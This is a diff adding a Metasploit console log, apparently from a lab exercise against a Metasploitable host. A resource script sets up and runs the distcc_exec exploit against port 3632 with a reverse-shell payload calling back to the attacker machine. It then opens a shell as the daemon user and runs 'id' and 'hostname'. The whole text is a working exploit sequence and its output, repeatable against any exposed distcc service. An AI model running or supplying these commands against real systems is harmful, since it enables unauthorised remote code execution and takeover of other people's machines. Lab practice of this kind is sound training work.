@@ -1,0 +1,26 @@
+[*] Processing escal_01_distcc.rc for ERB directives.
+resource (escal_01_distcc.rc)> use exploit/unix/misc/distcc_exec
+resource (escal_01_distcc.rc)> set RHOSTS 192.168.56.101
+RHOSTS => 192.168.56.101
+resource (escal_01_distcc.rc)> set RPORT 3632
+RPORT => 3632
+resource (escal_01_distcc.rc)> set PAYLOAD cmd/unix/reverse
+PAYLOAD => cmd/unix/reverse
+resource (escal_01_distcc.rc)> set LHOST 192.168.56.102
+LHOST => 192.168.56.102
+resource (escal_01_distcc.rc)> set LPORT 4500
+LPORT => 4500
+resource (escal_01_distcc.rc)> run
+[*] Started reverse TCP double handler on 192.168.56.102:4500
+[*] Accepted the first client connection...
+[*] Accepted the second client connection...
+[*] Command: echo 8kP2mZ9qT1wX;
+[*] Writing to socket A
+[*] Writing to socket B
+[*] Reading from sockets...
+[*] Command shell session 1 opened (192.168.56.102:4500 -> 192.168.56.101:49215) at 2026-12-11 17:12:03 -0500
+
+id
+uid=1(daemon) gid=1(daemon) groups=1(daemon)
+hostname
+metasploitable
